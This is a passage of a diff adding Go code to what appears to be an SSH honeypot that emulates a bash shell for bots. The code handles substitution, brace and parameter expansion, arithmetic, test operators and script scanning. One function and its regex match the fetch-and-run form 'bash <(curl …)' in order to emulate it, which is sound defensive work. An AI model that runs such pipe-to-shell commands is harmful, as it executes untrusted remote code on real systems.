++			b.WriteString(`.*`)
++		case c == '?':
++			b.WriteString(`.`)
++		case c == '[':
++			end := strings.IndexRune(string(rs[min(i+2, len(rs)):]), ']')
++			if end < 0 {
++				b.WriteString(`\[`)
++				continue
++			}
++			set := string(rs[i+1:min(i+2, len(rs))]) + string(rs[min(i+2, len(rs)):])[:end]
++			if strings.HasPrefix(set, "!") {
++				set = "^" + set[1:]
++			}
++			b.WriteString("[" + strings.ReplaceAll(set, `\`, `\\`) + "]")
++			i += 2 + len([]rune(string(rs[min(i+2, len(rs)):])[:end]))
++		default:
++			b.WriteString(regexp.QuoteMeta(string(c)))
++		}
++	}
++	re, err := regexp.Compile(b.String() + `$`)
++	if err != nil {
++		return nil
++	}
++	return re
++}
++
++// tokensQuiet expands a word without cutting it at its spaces.
++func tokensQuiet(s string, vars map[string]string) []string {
++	return tokensOf(s, vars, false)
++}
++
++// ---------------- $( ) and { , } ----------------
++
++// shQuote writes a word so that it reads back as it is.
++func shQuote(w string) string {
++	if w != "" && !strings.ContainsAny(w, " \t\n\r'\"\\$`;&|<>(){}*?[]#~!") {
++		return w
++	}
++	return "'" + strings.ReplaceAll(w, "'", `'\''`) + "'"
++}
++
++// shShow writes the words of a command for somebody to read: patterns stay bare.
++func shShow(tk []string) string {
++	out := make([]string, len(tk))
++	for i, w := range tk {
++		if out[i] = w; w == "" || strings.ContainsAny(w, " \t\n\r'\"\\$`;&|<>()#") {
++			out[i] = shQuote(w)
++		}
++	}
++	return strings.Join(out, " ")
++}
++
++// hasVar: there is a variable outside single quotes.
++func hasVar(s string) bool {
++	sq, dq := false, false
++	for i := 0; i < len(s); i++ {
++		switch c := s[i]; {
++		case sq:
++			sq = c != '\''
++		case c == '\\':
++			i++
++		case c == '\'' && !dq:
++			sq = true
++		case c == '"':
++			dq = !dq
++		case c == '$' && i+1 < len(s) && s[i+1] != ' ' && s[i+1] != '"':
++			return true
++		}
++	}
++	return false
++}
++
++// splitErrors tells what a command wrote to stderr from the rest.
++func splitErrors(out string) (std, errs string) {
++	if !strings.Contains(out, ": ") {
++		return out, ""
++	}
++	var a, b strings.Builder
++	for _, l := range strings.SplitAfter(out, "\n") {
++		if t := strings.TrimSuffix(l, "\n"); t != "" && reErrLine.MatchString(t) {
++			b.WriteString(t + "\n")
++		} else {
++			a.WriteString(l)
++		}
++	}
++	return a.String(), b.String()
++}
++
++var reToErr = regexp.MustCompile(`(?:^|\s)1?>&2(?:\s|$)`)
++
++// apart runs f and gives back what it sent to stderr on its own.
++func (fs *fakeFS) apart(f func() (string, bool)) (out, errs string, ok bool) {
++	old := fs.sc.errs
++	fs.sc.errs = ""
++	fs.sc.catch++
++	out, ok = f()
++	fs.sc.catch--
++	errs, fs.sc.errs = fs.sc.errs, old
++	return out, errs, ok
++}
++
++// substitute runs every $( ) and ` ` of a command and puts what it prints in
++// its place, quoted so that nothing in it is read as shell again.
++func (fs *fakeFS) substitute(raw string, answer func(string) (string, string)) (string, string) {
++	if !strings.Contains(raw, "$(") && !strings.Contains(raw, "`") {
++		return raw, ""
++	}
++	var b, errs strings.Builder
++	rs := []rune(raw)
++	dq, word := false, 0 // where the word started, in b
++	for i := 0; i < len(rs); i++ {
++		c := rs[i]
++		switch {
++		case c == '\\' && i+1 < len(rs):
++			b.WriteRune(c)
++			i++
++			b.WriteRune(rs[i])
++			continue
++		case c == '\'' && !dq:
++			j := i + 1
++			for j < len(rs) && rs[j] != '\'' {
++				j++
++			}
++			b.WriteString(string(rs[i:min(j+1, len(rs))]))
++			i = j
++			continue
++		case c == '"':
++			dq = !dq
++		case isSpace(c) && !dq:
++			b.WriteRune(c)
++			word = b.Len()
++			continue
++		}
++		var inner string
++		next := -1
++		switch {
++		case c == '`':
++			j := i + 1
++			for j < len(rs) && rs[j] != '`' {
++				if rs[j] == '\\' && j+1 < len(rs) {
++					j++
++				}
++				j++
++			}
++			if j < len(rs) {
++				inner, next = strings.NewReplacer("\\`", "`", `\$`, "$", `\\`, `\`).Replace(string(rs[i+1:j])), j
++			}
++		case c == '$' && i+1 < len(rs) && rs[i+1] == '(' && !(i+2 < len(rs) && rs[i+2] == '('):
++			if end := scanShell(rs[i+1:], true).end; end > 0 {
++				inner, next = string(rs[i+2:i+1+end]), i+1+end
++			}
++		}
++		if next < 0 {
++			b.WriteRune(c)
++			continue
++		}
++		i = next
++		in, target := fs.stdin, fs.piped
++		fs.piped = true
++		out, side, ok := fs.apart(func() (string, bool) { return fs.subshell(inner, nil, answer) })
++		fs.stdin, fs.piped = in, target
++		fs.sc.subOK = ok
++		out, bad := splitErrors(out)
++		errs.WriteString(side + bad)
++		out = strings.TrimRight(strings.ReplaceAll(out, "\x00", ""), "\n")
++		switch {
++		case dq:
++			b.WriteString(strings.NewReplacer(`\`, `\\`, `"`, `\"`, "$", `\$`, "`", "\\`").Replace(out))
++		case reVarAssign.MatchString(b.String()[word:]):
++			b.WriteString(shQuote(out))
++		default:
++			var ws []string
++			for _, w := range strings.Fields(out) {
++				ws = append(ws, shQuote(w))
++			}
++			b.WriteString(strings.Join(ws, " "))
++		}
++	}
++	return b.String(), errs.String()
++}
++
++var reBraceSeq = regexp.MustCompile(`^(-?\d+|[A-Za-z])\.\.(-?\d+|[A-Za-z])$`)
++
++// braces expands {a,b} and {1..9} outside quotes.
++func braces(raw string) string {
++	if !strings.Contains(raw, "{") || !strings.Contains(raw, ",") && !strings.Contains(raw, "..") {
++		return raw
++	}
++	var out []string
++	rs := []rune(raw)
++	from, room := 0, 2000
++	sc := scanShell(rs, false)
++	if sc.open {
++		return raw
++	}
++	for i := 0; i <= len(rs); i++ {
++		if i == len(rs) || isSpace(rs[i]) && sc.plain[i] {
++			w := string(rs[from:i])
++			if ws := braceWord(w, &room); len(ws) > 0 {
++				w = strings.Join(ws, " ")
++			}
++			out = append(out, w)
++			if i < len(rs) {
++				out = append(out, string(rs[i]))
++			}
++			from = i + 1
++		}
++	}
++	return strings.Join(out, "")
++}
++
++func braceWord(w string, room *int) []string {
++	rs := []rune(w)
++	sc := scanShell(rs, false)
++	for i, c := range rs {
++		if c != '{' || !sc.plain[i] || i > 0 && rs[i-1] == '$' {
++			continue
++		}
++		depth, from, end := 0, i+1, -1
++		var parts []string
++		for j := i + 1; j < len(rs); j++ {
++			switch {
++			case !sc.plain[j]:
++			case rs[j] == '{':
++				depth++
++			case rs[j] == '}' && depth > 0:
++				depth--
++			case rs[j] == '}':
++				parts, end = append(parts, string(rs[from:j])), j
++			case rs[j] == ',' && depth == 0:
++				parts = append(parts, string(rs[from:j]))
++				from = j + 1
++			}
++			if end >= 0 {
++				break
++			}
++		}
++		if end < 0 {
++			return nil
++		}
++		if len(parts) == 1 {
++			parts = braceSeq(parts[0])
++		}
++		if len(parts) == 0 {
++			continue
++		}
++		var out []string
++		for _, p := range parts {
++			one := string(rs[:i]) + p + string(rs[end+1:])
++			if *room--; *room < 0 {
++				return out
++			}
++			if more := braceWord(one, room); len(more) > 0 {
++				out = append(out, more...)
++			} else {
++				out = append(out, one)
++			}
++		}
++		return out
++	}
++	return nil
++}
++
++func braceSeq(s string) []string {
++	m := reBraceSeq.FindStringSubmatch(s)
++	if m == nil {
++		return nil
++	}
++	a, e1 := strconv.Atoi(m[1])
++	z, e2 := strconv.Atoi(m[2])
++	letters := e1 != nil && e2 != nil
++	if letters {
++		a, z = int(m[1][0]), int(m[2][0])
++	} else if e1 != nil || e2 != nil {
++		return nil
++	}
++	step := 1
++	if a > z {
++		step = -1
++	}
++	width := 0
++	if !letters && (len(m[1]) > 1 && m[1][0] == '0' || len(m[2]) > 1 && m[2][0] == '0') {
++		width = max(len(m[1]), len(m[2]))
++	}
++	var out []string
++	for n := a; len(out) < 2000; n += step {
++		if letters {
++			out = append(out, string(rune(n)))
++		} else {
++			t := strconv.Itoa(n)
++			for len(t) < width {
++				t = "0" + t
++			}
++			out = append(out, t)
++		}
++		if n == z {
++			break
++		}
++	}
++	return out
++}
++
++// ---------------- ${ } ----------------
++
++// param is the value of what stands between ${ and }.
++func param(e string, vars map[string]string) string {
++	if n, ok := strings.CutPrefix(e, "#"); ok && n != "" {
++		return strconv.Itoa(len([]rune(special(n, vars))))
++	}
++	i := 0
++	for i < len(e) && (e[i] == '_' || e[i] >= '0' && e[i] <= '9' || e[i] >= 'A' && e[i] <= 'Z' || e[i] >= 'a' && e[i] <= 'z') {
++		i++
++	}
++	if i == 0 && e != "" {
++		i = 1
++	}
++	name, op := e[:i], e[i:]
++	v, set := special(name, vars), false
++	if _, set = vars[name]; !set {
++		set = v != ""
++	}
++	word := func(s string) string { return strings.Join(tokensOf(s, vars, false), " ") }
++	if op == "" {
++		return v
++	}
++	colon := strings.HasPrefix(op, ":")
++	k := strings.TrimPrefix(op, ":")
++	if k != "" && strings.IndexByte("-=+?", k[0]) >= 0 {
++		has := set && (!colon || v != "")
++		switch k[0] {
++		case '-':
++			if !has {
++				return word(k[1:])
++			}
++		case '=':
++			if !has {
++				v = word(k[1:])
++				if vars != nil {
++					vars[name] = v
++				}
++				return v
++			}
++		case '+':
++			if has {
++				return word(k[1:])
++			}
++			return ""
++		}
++		return v
++	}
++	if colon { // ${v:1:3}
++		a, n, two := strings.Cut(k, ":")
++		rs := []rune(v)
++		from, ok := arith(strings.TrimSpace(a), vars)
++		if !ok {
++			return v
++		}
++		if from < 0 {
++			from += int64(len(rs))
++		}
++		from = min(max(from, 0), int64(len(rs)))
++		to := int64(len(rs))
++		if two {
++			if m, ok := arith(strings.TrimSpace(n), vars); ok && m >= 0 {
++				to = min(from+m, to)
++			} else if ok {
++				to = max(to+m, from)
++			}
++		}
++		return string(rs[from:to])
++	}
++	switch op[0] {
++	case '#', '%':
++		long := len(op) > 1 && op[1] == op[0]
++		pat := strings.TrimLeft(op[1:], "")
++		if long {
++			pat = op[2:]
++		}
++		re := shellGlob(pat, vars)
++		if re == nil {
++			return v
++		}
++		best := v
++		for n := 0; n <= len(v); n++ {
++			cutAt, part := n, v[:n]
++			if op[0] == '%' {
++				part = v[n:]
++			}
++			if !re.MatchString(part) {
++				continue
++			}
++			if op[0] == '#' {
++				best = v[cutAt:]
++				if !long {
++					return best
++				}
++			} else {
++				best = v[:cutAt]
++				if long {
++					return best
++				}
++			}
++		}
++		return best
++	case '/':
++		all := strings.HasPrefix(op, "//")
++		pat, to, _ := strings.Cut(strings.TrimLeft(op, "/"), "/")
++		re := shellGlob(pat, vars)
++		if re == nil || pat == "" {
++			return v
++		}
++		loose, err := regexp.Compile(strings.TrimSuffix(strings.Replace(re.String(), "^", "", 1), "$"))
++		if err != nil {
++			return v
++		}
++		done := false
++		return loose.ReplaceAllStringFunc(v, func(m string) string {
++			if done && !all {
++				return m
++			}
++			done = true
++			return word(to)
++		})
++	case '^':
++		return strings.ToUpper(v)
++	case ',':
++		return strings.ToLower(v)
++	}
++	return v
++}
++
++// special is a variable, or one of $? $$ $# $@ $* $- $! $0.
++func special(name string, vars map[string]string) string {
++	if v, ok := vars[name]; ok {
++		return v
++	}
++	switch name {
++	case "?", "#":
++		return "0"
++	case "0":
++		return "bash"
++	case "$":
++		return "4212" // the answer table says so too
++	case "-":
++		return "hBc"
++	case "PPID":
++		return "4207"
++	case "@", "*":
++		return strings.Join(getArgs(vars)[1:], " ")
++	}
++	return ""
++}
++
++// ---------------- (( )) and [ ] ----------------
++
++var (
++	reArithSet = regexp.MustCompile(`^\s*([A-Za-z_]\w*)\s*(\+\+|--|[-+*/%]?=)\s*([^=].*)?$`)
++	reArithPre = regexp.MustCompile(`^\s*(\+\+|--)\s*([A-Za-z_]\w*)\s*$`)
++	reArithCmp = regexp.MustCompile(`^(.*?[^<>=!])(<=|>=|==|!=|<|>)([^<>=].*)$`)
++)
++
++// arithSplit takes a ? b : c, a || b and a && b apart, outside brackets.
++func arithSplit(s string, vars map[string]string) (v int64, hit, ok bool) {
++	at := func(tok string, from int) int {
++		depth := 0
++		for i := from; i+len(tok) <= len(s); i++ {
++			switch {
++			case s[i] == '(':
++				depth++
++			case s[i] == ')':
++				depth--
++			case depth == 0 && s[i:i+len(tok)] == tok:
++				return i
++			}
++		}
++		return -1
++	}
++	bit := func(b bool) int64 {
++		if b {
++			return 1
++		}
++		return 0
++	}
++	if q := at("?", 0); q > 0 {
++		if c := at(":", q); c > 0 {
++			t, ok := arithDo(s[:q], vars)
++			if t != 0 {
++				v, ok2 := arithDo(s[q+1:c], vars)
++				return v, true, ok && ok2
++			}
++			v, ok2 := arithDo(s[c+1:], vars)
++			return v, true, ok && ok2
++		}
++	}
++	if i := at("||", 0); i > 0 {
++		a, ok1 := arithDo(s[:i], vars)
++		b, ok2 := arithDo(s[i+2:], vars)
++		return bit(a != 0 || b != 0), true, ok1 && ok2
++	}
++	if i := at("&&", 0); i > 0 {
++		a, ok1 := arithDo(s[:i], vars)
++		b, ok2 := arithDo(s[i+2:], vars)
++		return bit(a != 0 && b != 0), true, ok1 && ok2
++	}
++	return 0, false, false
++}
++
++// seqCmd is seq [first [step]] last.
++func seqCmd(args []string) (string, bool) {
++	n := []int64{1, 1, 0}
++	for i, a := range args {
++		v, err := strconv.ParseInt(a, 10, 64)
++		if err != nil || len(args) > 3 {
++			return "", false
++		}
++		switch {
++		case i == len(args)-1:
++			n[2] = v
++		case i == 0:
++			n[0] = v
++		default:
++			n[1] = v
++		}
++	}
++	if len(args) == 0 || n[1] == 0 {
++		return "", false
++	}
++	var b strings.Builder
++	for v := n[0]; (n[1] > 0 && v <= n[2] || n[1] < 0 && v >= n[2]) && b.Len() < whileOut; v += n[1] {
++		b.WriteString(strconv.FormatInt(v, 10) + "\n")
++	}
++	return b.String(), true
++}
++
++// arithDo works out what stands between (( and )), assignments and comparisons too.
++func arithDo(s string, vars map[string]string) (int64, bool) {
++	if v, hit, ok := arithSplit(s, vars); hit {
++		return v, ok
++	}
++	if m := reArithPre.FindStringSubmatch(s); m != nil {
++		s = m[2] + m[1]
++		v, ok := arithDo(s, vars)
++		if m[1] == "++" {
++			return v + 1, ok
++		}
++		return v - 1, ok
++	}
++	if m := reArithSet.FindStringSubmatch(s); m != nil && (m[3] != "" || m[2] == "++" || m[2] == "--") {
++		old, _ := strconv.ParseInt(vars[m[1]], 10, 64)
++		if m[2] == "++" || m[2] == "--" {
++			d := int64(1)
++			if m[2] == "--" {
++				d = -1
++			}
++			vars[m[1]] = strconv.FormatInt(old+d, 10)
++			return old, true
++		}
++		e := m[3]
++		if m[2] != "=" {
++			e = strconv.FormatInt(old, 10) + m[2][:1] + "(" + e + ")"
++		}
++		v, ok := arithDo(e, vars)
++		if ok {
++			vars[m[1]] = strconv.FormatInt(v, 10)
++		}
++		return v, ok
++	}
++	if m := reArithCmp.FindStringSubmatch(s); m != nil {
++		a, ok1 := arith(m[1], vars)
++		b, ok2 := arith(m[3], vars)
++		yes := map[string]bool{"<": a < b, ">": a > b, "<=": a <= b, ">=": a >= b, "==": a == b, "!=": a != b}[m[2]]
++		if yes {
++			return 1, ok1 && ok2
++		}
++		return 0, ok1 && ok2
++	}
++	return arith(s, vars)
++}
++
++// testArgs works out [ … ] and [[ … ]]; known is false for a test it cannot do.
++type testArgs struct {
++	fs     *fakeFS
++	a      []string
++	double bool
++	bad    bool
++}
++
++func (t *testArgs) next() string {
++	if len(t.a) == 0 {
++		return ""
++	}
++	return t.a[0]
++}
++
++func (t *testArgs) or() bool {
++	v := t.and()
++	for w := t.next(); len(t.a) > 0 && (w == "-o" && !t.double || w == "||"); w = t.next() {
++		t.a = t.a[1:]
++		r := t.and()
++		v = v || r
++	}
++	return v
++}
++
++func (t *testArgs) and() bool {
++	v := t.not()
++	for w := t.next(); len(t.a) > 0 && (w == "-a" && !t.double || w == "&&"); w = t.next() {
++		t.a = t.a[1:]
++		r := t.not()
++		v = v && r
++	}
++	return v
++}
++
++var testTwo = map[string]bool{"=": true, "==": true, "!=": true, "=~": true, "<": true, ">": true, "-eq": true, "-ne": true, "-lt": true,
++	"-le": true, "-gt": true, "-ge": true, "-nt": true, "-ot": true, "-ef": true}
++
++func (t *testArgs) not() bool {
++	if len(t.a) == 0 {
++		return false
++	}
++	if t.a[0] == "!" && len(t.a) > 1 {
++		t.a = t.a[1:]
++		return !t.not()
++	}
++	if len(t.a) >= 3 && testTwo[t.a[1]] {
++		x, op, y := t.a[0], t.a[1], t.a[2]
++		t.a = t.a[3:]
++		return t.two(x, op, y)
++	}
++	if t.a[0] == "(" {
++		t.a = t.a[1:]
++		v := t.or()
++		if t.next() != ")" {
++			t.bad = true
++			return false
++		}
++		t.a = t.a[1:]
++		return v
++	}
++	if f := t.a[0]; len(f) == 2 && f[0] == '-' && strings.IndexByte("abcdefghknoprstuwxzLOGNSv", f[1]) >= 0 {
++		if len(t.a) == 1 {
++			t.a = nil
++			return !(t.double && f != "-z") || t.double && f == "-z"
++		}
++		p := t.a[1]
++		t.a = t.a[2:]
++		return t.one(f, p)
++	}
++	v := t.a[0] != ""
++	t.a = t.a[1:]
++	return v
++}
++
++func (t *testArgs) two(x, op, y string) bool {
++	switch op {
++	case "=", "==", "!=":
++		eq := x == y
++		if t.double {
++			if re := shellGlob(y, nil); re != nil {
++				eq = eq || re.MatchString(x)
++			}
++		}
++		return eq == (op != "!=")
++	case "=~":
++		re, err := regexp.Compile(y)
++		if err != nil {
++			t.bad = true
++			return false
++		}
++		return re.MatchString(x)
++	case "<":
++		return x < y
++	case ">":
++		return x > y
++	case "-nt", "-ot", "-ef":
++		a, b := t.fs.ents[t.fs.resolve(x)], t.fs.ents[t.fs.resolve(y)]
++		switch {
++		case op == "-ef":
++			return a != nil && a == b
++		case op == "-nt":
++			return a != nil && (b == nil || a.mt > b.mt)
++		}
++		return b != nil && (a == nil || a.mt < b.mt)
++	}
++	a, e1 := strconv.ParseInt(strings.TrimSpace(x), 10, 64)
++	b, e2 := strconv.ParseInt(strings.TrimSpace(y), 10, 64)
++	if e1 != nil || e2 != nil {
++		t.fs.testErr = "-bash: [: " + x + ": integer expression expected\n"
++		if e1 == nil {
++			t.fs.testErr = "-bash: [: " + y + ": integer expression expected\n"
++		}
++		return false
++	}
++	switch op {
++	case "-eq":
++		return a == b
++	case "-ne":
++		return a != b
++	case "-lt":
++		return a < b
++	case "-le":
++		return a <= b
++	case "-gt":
++		return a > b
++	}
++	return a >= b
++}
++
++func (t *testArgs) one(flag, p string) bool {
++	fs := t.fs
++	switch flag {
++	case "-z":
++		return p == ""
++	case "-n":
++		return p != ""
++	case "-t":
++		return fs.interactive
++	case "-v":
++		_, ok := fs.vars[p]
++		return ok
++	case "-o":
++		return false
++	}
++	if p == "" {
++		return false
++	}
++	rp := fs.resolve(p)
++	e := fs.ents[rp]
++	if e == nil && sysDir(rp) {
++		e = &fakeEnt{dir: true, exec: true, size: 4096}
++	}
++	bin := e == nil && knownBins[path.Base(rp)] != "" && sysDir(path.Dir(rp))
++	if bin {
++		e = &fakeEnt{exec: true, size: 1 << 16}
++	}
++	if e == nil && (flag == "-e" || flag == "-f" || flag == "-r" || flag == "-s") && !fs.missing(rp) && !reHoneypotPath.MatchString(rp) {
++		e = &fakeEnt{size: 1} // a system file only the answer table knows about
++	}
++	switch flag {
++	case "-e", "-a":
++		return e != nil
++	case "-f":
++		return e != nil && !e.dir && e.dev == ""
++	case "-d":
++		return e != nil && e.dir
++	case "-s":
++		return e != nil && e.size > 0
++	case "-x":
++		return e != nil && (e.exec || e.dir)
++	case "-r":
++		return e != nil && !fs.denied(rp, false)
++	case "-w":
++		return e != nil && !fs.denied(rp, true)
++	case "-c":
++		return e != nil && e.dev != ""
++	case "-O", "-G":
++		return e != nil
++	}
++	return false // no links, sockets, pipes or block devices here
++}
++
++// ---------------- the redirections after a block ----------------
++
++// blockTail sends what a block printed where the text after it says.
++func (fs *fakeFS) blockTail(tail, res string, ok bool, answer func(string) (string, string)) (string, bool) {
++	stages := splitPipe(tail)
++	if reStderrNull.MatchString(" " + stages[0]) {
++		res = dropErrLines(res)
++	}
++	if _, target, app := stripRedir("x " + stages[0]); target != "" {
++		if tt := tokensVars(target, fs.vars); len(tt) == 1 {
++			target = tt[0]
++		}
++		_, errs := splitErrors(res)
++		if strings.Contains(stages[0], "2>&1") || strings.Contains(stages[0], "&>") {
++			errs = ""
++		}
++		if fs.denied(fs.resolve(target), true) {
++			return "-bash: " + target + ": Permission denied\n", false
++		}
++		if errs != "" {
++			res = dropErrLines(res)
++		}
++		fs.writeTarget(target, app, res)
++		res = errs
++	}
++	if len(stages) > 1 {
++		res, ok, _ = fs.pipeStages(stages[1:], res, ok, true, answer)
++	}
++	return res, ok
++}
++
++var reTailIn = regexp.MustCompile(`(?:^|\s)<\s*([^\s<>&|(]+)`)
++
++var reHereTail = regexp.MustCompile("^(.*?)(?:<<<\\s*('[^']*'|\"[^\"]*\"|[^\\s;|&<>]+)|<<\x01(\\d+))(.*)$")
++
++// hereTail takes `<<< word` or a here-document off what follows a block.
++func (fs *fakeFS) hereTail(tail string) (rest, text string, fed bool) {
++	m := reHereTail.FindStringSubmatch(tail)
++	if m == nil {
++		return tail, "", false
++	}
++	if m[3] != "" {
++		k, _ := strconv.Atoi(m[3])
++		if k >= len(fs.sc.docs) {
++			return tail, "", false
++		}
++		return m[1] + m[4], fs.hereDoc(k), true
++	}
++	w, _ := fs.substitute(m[2], fs.ans)
++	return m[1] + m[4], strings.Join(tokensQuiet(w, fs.vars), " ") + "\n", true
++}
++
++var reShFile = regexp.MustCompile(`(?s)^(?:sudo\s+)?(?:\S*/)?(bash|sh|zsh|source|\.)\s+(?:-\w+\s+)*<\(`)
++
++// execShFile runs bash <(curl …).
++func (fs *fakeFS) execShFile(raw string, answer func(string) (string, string)) (out string, ok, hit bool) {
++	m := reShFile.FindStringSubmatch(raw)
++	if m == nil {
++		return "", false, false
++	}
++	rs := []rune(raw[len(m[0])-1:])
++	end := scanShell(rs, true).end
++	if end <= 0 {
++		return "", false, false
++	}
++	src, errs, _ := fs.apart(func() (string, bool) { return fs.subshell(string(rs[1:end]), nil, answer) })
++	time.Sleep(700 * time.Millisecond)
++	out, ok = fs.subshell(src, append([]string{"/dev/fd/63"}, tokensVars(string(rs[end+1:]), fs.vars)...), answer)
++	return errs + out, ok, true
++}
++
++// execGroup runs ( … ) and { …; } with what follows them.
++func (fs *fakeFS) execGroup(raw, stdin string, answer func(string) (string, string)) (out string, ok, hit bool) {
++	kind, body, tail, isGroup := groupOf(raw)
++	if !isGroup {
++		return "", false, false
++	}
++	if kind == '(' && strings.HasPrefix(body, "(") && strings.HasSuffix(body, ")") && tail == "" { // (( … ))
++		if v, good := arithDo(body[1:len(body)-1], fs.vars); good {
++			return "", v != 0, true
++		}
++	}
++	in := fs.stdin
++	if t, text, fed := fs.hereTail(tail); fed {
++		tail, stdin = t, text
++	} else if m := reTailIn.FindStringSubmatch(tail); m != nil {
++		if tt := tokensVars(m[1], fs.vars); len(tt) == 1 {
++			if e := fs.ents[fs.resolve(tt[0])]; e == nil && tt[0] != "/dev/null" {
++				return "-bash: " + tt[0] + ": No such file or directory\n", false, true
++			} else if e != nil {
++				stdin = e.data
++			}
++		}
++		tail = strings.Replace(tail, m[0], " ", 1)
++	}
++	background := strings.HasSuffix(tail, "&") && !strings.HasSuffix(tail, "&&")
++	if background {
++		tail = strings.TrimSuffix(tail, "&")
++	}
++	fs.stdin = stdin
++	if stages := splitPipe(tail); reStderrNull.MatchString(" "+stages[0]) && kind != 0 {
++		out, _, ok = fs.apart(func() (string, bool) {
++			o, good, _ := fs.execGroup(string(kind)+body+map[byte]string{'(': ")", '{': "}"}[kind], stdin, answer)
++			return o, good
++		})
++	} else if kind == '(' || background {
++		out, ok = fs.subshell(body, nil, answer)
++	} else {
++		out, _ = fs.runText(body, answer)
++		ok = fs.vars["?"] == "0" || fs.vars["?"] == ""
++		if !ok && fs.sc.code == 0 {
++			fs.sc.code, _ = strconv.Atoi(fs.vars["?"])
++		}
++	}
++	fs.stdin = in
++	out, ok = fs.blockTail(tail, out, ok, answer)
++	return out, ok || background, true
++}
++
++// forWords are the values a for loop goes through.
++func (fs *fakeFS) forWords(list string, answer func(string) (string, string)) ([]string, string) {
++	list, errs := fs.substitute(braces(list), answer)
++	return fs.expandList(tokensVars(list, fs.vars)), errs
++}
++
++var reForC = regexp.MustCompile(`(?s)^for\s*\(\((.*?);(.*?);(.*?)\)\)$`)
++
++// execForC runs for ((i=0; i<9; i++)).
++func (fs *fakeFS) execForC(steps []step, i *int, answer func(string) (string, string), b *strings.Builder, name *string) (bool, bool) {
++	m := reForC.FindStringSubmatch(steps[*i].text)
++	if m == nil {
++		return false, true
++	}
++	body, next, tail := loopBody(steps, *i+1)
++	*i = next
++	arithDo(m[1], fs.vars)
++	ok := true
++	end := time.Now().Add(whileMax)
++	var out strings.Builder
++	fs.forLoop++
++	for n := 0; n < 2000 && out.Len() < whileOut && time.Now().Before(end); n++ {
++		if v, good := arithDo(m[2], fs.vars); strings.TrimSpace(m[2]) != "" && (!good || v == 0) {
++			break
++		}
++		ok = fs.runSteps(body, answer, &out, name)
++		stop := fs.brk == 'b'
++		fs.brk = 0
++		if stop || fs.stopped() || fs.away() {
++			break
++		}
++		arithDo(m[3], fs.vars)
++	}
++	fs.forLoop--
++	res, ok2 := fs.blockTail(tail, out.String(), ok, answer)
++	b.WriteString(res)
++	return true, ok2
++}
+diff --git a/internal/protocols/strategies/SSH/script_scan.go b/internal/protocols/strategies/SSH/script_scan.go
+new file mode 100644
+index 0000000..b3b085b
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/script_scan.go
+@@ -0,0 +1,456 @@
++package SSH
++
++import (
++	"regexp"
++	"strings"
++)
++
++// ATLAS//ICE: how a script is cut into commands. Bots send whole scripts in one
++// go, and a shell that reads them line by line answers "fi: command not found".
++
++// shellScan is what one pass over a script finds out.
++type shellScan struct {
++	plain []bool // not quoted and not inside $( ), ( ), { }, [[ ]] or case … esac
++	skip  []bool // comments and joined lines
++	open  bool   // a quote or a bracket is still open
++	block int    // if, for, while still waiting for their end
++	end   int    // where the first bracket closed, -1 when it did not
++}
++
++type scanLevel struct {
++	close byte // what ends it: ) } " ` ] $ (for ${ }) or e (esac)
++	word  bool // it is part of a word: $( ) rather than ( )
++	in    bool // case: past its `in`
++}
++
++func isSpace(c rune) bool { return c == ' ' || c == '\t' || c == '\n' || c == '\r' }
++
++// scanShell reads a script once. With first set it stops where the bracket that
++// opens it closes.
++func scanShell(rs []rune, first bool) shellScan {
++	s := shellScan{plain: make([]bool, len(rs)), skip: make([]bool, len(rs)), end: -1}
++	var st []scanLevel
++	cmd := true // the next word is a command
++	push := func(l scanLevel) { st = append(st, l) }
++	pop := func() scanLevel {
++		l := st[len(st)-1]
++		st = st[:len(st)-1]
++		return l
++	}
++	at := func(i int) rune {
++		if i >= 0 && i < len(rs) {
++			return rs[i]
++		}
++		return 0
++	}
++	// quoted skips '…' or $'…' and returns the place after it
++	quoted := func(i int, ansi bool) int {
++		for j := i; j < len(rs); j++ {
++			if ansi && rs[j] == '\\' {
++				j++
++			} else if rs[j] == '\'' {
++				return j + 1
++			}
++		}
++		s.open = true
++		return len(rs)
++	}
++	for i := 0; i < len(rs); {
++		if first && s.end < 0 && len(st) == 0 && i > 0 {
++			s.end = i - 1
++			return s
++		}
++		c, top := rs[i], byte(0)
++		if len(st) > 0 {
++			top = st[len(st)-1].close
++		}
++		s.plain[i] = top == 0
++		if c == '\\' && i+1 < len(rs) {
++			if top != 0 || rs[i+1] != '\n' {
++				cmd = false
++			} else {
++				s.skip[i], s.skip[i+1] = true, true
++			}
++			s.plain[i] = false
++			i += 2
++			continue
++		}
++		if c == '$' && top != '`' {
++			switch at(i + 1) {
++			case '(':
++				push(scanLevel{close: ')', word: true})
++				cmd = true
++				i += 2
++				continue
++			case '{':
++				push(scanLevel{close: '$', word: true})
++				i += 2
++				continue
++			case '\'':
++				if top != '"' {
++					i, cmd = quoted(i+2, true), false
++					continue
++				}
++			}
++		}
++		switch top {
++		case '"', '`', '$':
++			switch {
++			case c == '"' && top == '"', c == '`' && top == '`', c == '}' && top == '$':
++				pop()
++				cmd = false
++			case c == '`' && top != '`':
++				push(scanLevel{close: '`', word: true})
++			case c == '"' && top == '$':
++				push(scanLevel{close: '"', word: true})
++			case c == '\'' && top == '$':
++				i = quoted(i+1, false)
++				continue
++			}
++			i++
++			continue
++		}
++		switch {
++		case c == '\'':
++			s.plain[i] = false
++			i, cmd = quoted(i+1, false), false
++			continue
++		case c == '"' || c == '`':
++			push(scanLevel{close: byte(c), word: true})
++			cmd = false
++		case c == '#' && (i == 0 || isSpace(at(i-1)) || strings.ContainsRune(";&|(", at(i-1))) && top != ']':
++			for ; i < len(rs) && rs[i] != '\n'; i++ {
++				s.skip[i] = true
++			}
++			continue
++		case c == '(':
++			push(scanLevel{close: ')'})
++			cmd = true
++		case c == ')':
++			cmd = true
++			if top == ')' {
++				cmd = !pop().word
++				if at(i-1) == '(' { // name() and its body on the next line
++					j := i + 1
++					for j < len(rs) && isSpace(rs[j]) {
++						j++
++					}
++					if at(j) == '{' {
++						for k := i + 1; k < j; k++ {
++							s.skip[k] = true
++						}
++						i = j
++						continue
++					}
++				}
++			}
++		case c == ';' || c == '\n' || c == '|':
++			cmd = top != ']'
++		case c == '&':
++			if p := at(i - 1); p != '>' && p != '<' && at(i+1) != '>' && top != ']' {
++				cmd = true
++			}
++		case isSpace(c):
++		default:
++			j := i
++			for j < len(rs) && !isSpace(rs[j]) && !strings.ContainsRune(";&|()<>\"'`$\\", rs[j]) {
++				j++
++			}
++			if j == i { // < or > or a lone $
++				i++
++				continue
++			}
++			w := string(rs[i:j])
++			fresh := i == 0 || isSpace(at(i-1)) || strings.ContainsRune(";&|()", at(i-1))
